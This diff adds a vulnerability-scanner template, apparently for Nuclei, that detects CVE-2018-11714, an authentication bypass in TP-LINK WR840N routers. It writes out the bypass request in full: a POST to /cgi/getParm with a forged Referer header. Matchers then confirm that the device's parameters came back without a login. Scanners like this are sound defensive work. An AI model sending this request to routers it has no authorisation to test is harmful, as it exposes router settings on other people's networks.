@@ -1,0 +1,34 @@
+id: tp-link-wr840n-auth-bypass
+info:
+  name: TP-LINK WR840N v6 up to 0.9.1 4.16 - Improper Authentication
+  severity: critical
+  tags:
+  - tp-link
+  - auth-bypass
+  - vuln
+  cve: CVE-2018-11714
+requests:
+- raw:
+  - 'POST /cgi/getParm HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Referer: http://tplinkwifi.net
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - $.ret=0;
+    - 'var '
+  - type: word
+    part: all
+    condition: or
+    words:
+    - application/javascript
+  - type: status
+    status:
+    - 200
